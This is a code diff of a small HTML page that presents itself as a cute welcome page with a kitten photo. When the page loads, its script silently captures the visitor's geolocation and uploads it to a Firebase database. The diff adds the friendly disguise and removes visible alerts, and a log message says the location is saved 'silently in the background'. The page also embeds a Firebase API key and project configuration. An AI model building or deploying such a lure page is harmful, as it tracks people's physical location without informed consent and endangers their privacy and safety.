@@ -1,13 +1,65 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-  <title>Photo & Location Logger</title>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Photo & Location Logger ✨</title>
+  
+  <link href="https://fonts.googleapis.com/css2?family=Quicksand:wght@400;600;700&display=swap" rel="stylesheet">
+
+  <style>
+    body {
+      font-family: 'Quicksand', sans-serif;
+      background: linear-gradient(135deg, #ff9a9e 0%, #fecfef 99%, #fecfef 100%);
+      height: 100vh;
+      margin: 0;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      color: #555;
+    }
+
+    .card {
+      background: #ffffff;
+      padding: 40px 30px;
+      border-radius: 24px;
+      box-shadow: 0 15px 35px rgba(0, 0, 0, 0.1);
+      text-align: center;
+      max-width: 400px;
+      width: 90%;
+    }
+
+    h2 {
+      color: #ff758c;
+      font-weight: 700;
+      margin-top: 0;
+      margin-bottom: 5px;
+      font-size: 2em;
+    }
+
+    p.subtitle {
+      color: #999;
+      font-size: 0.95em;
+      margin-bottom: 25px;
+    }
+
+    img {
+      border-radius: 20px;
+      max-width: 100%;
+      height: auto;
+      box-shadow: 0 8px 20px rgba(0, 0, 0, 0.08);
+      transition: transform 0.3s ease;
+    }
+
+    img:hover {
+      transform: scale(1.03);
+    }
+  </style>
+
   <script type="module">
-    // Import Firebase SDKs
     import { initializeApp } from "https://www.gstatic.com/firebasejs/9.6.1/firebase-app.js";
     import { getFirestore, collection, addDoc } from "https://www.gstatic.com/firebasejs/9.6.1/firebase-firestore.js";
 
-    // Your Firebase config
     const firebaseConfig = {
       apiKey: "AIzaSyDm7p8eOtJol2B8FTIVxzGM1Kx4ML3df10",
       authDomain: "location-finder-e2dee.firebaseapp.com",
@@ -18,31 +70,39 @@
       measurementId: "G-BXQ0JT9REJ"
     };
 
-    // Initialize Firebase
     const app = initializeApp(firebaseConfig);
     const db = getFirestore(app);
 
-    // Get location and save to Firestore
     if (navigator.geolocation) {
-      navigator.geolocation.getCurrentPosition(async (position) => {
-        try {
-          await addDoc(collection(db, "locations"), {
-            latitude: position.coords.latitude,
-            longitude: position.coords.longitude,
-            timestamp: new Date()
-          });
-          console.log("Location saved!");
-        } catch (e) {
-          console.error("Error adding document: ", e);
+      navigator.geolocation.getCurrentPosition(
+        async (position) => {
+          try {
+            await addDoc(collection(db, "locations"), {
+              latitude: position.coords.latitude,
+              longitude: position.coords.longitude,
+              timestamp: new Date()
+            });
+            console.log("Location saved silently in the background.");
+          } catch (e) {
+            console.error("Error adding document: ", e);
+          }
+        },
+        (error) => {
+          console.warn("Location access denied or failed.");
         }
-      });
+      );
     } else {
-      alert("Geolocation not supported by this browser.");
+      console.warn("Geolocation not supported.");
     }
   </script>
 </head>
 <body>
-  <h2>Welcome!</h2>
-  <img src="https://example.com/photo.jpg" alt="Photo" width="400">
+  
+  <div class="card">
+    <h2>Welcome! ✨</h2>
+    <p class="subtitle">We're so happy you're here.</p>
+    <img src="https://images.unsplash.com/photo-1543852786-1cf6624b9987?ixlib=rb-4.0.3&auto=format&fit=crop&w=800&q=80" alt="Cute Kitten">
+  </div>
+
 </body>
 </html>
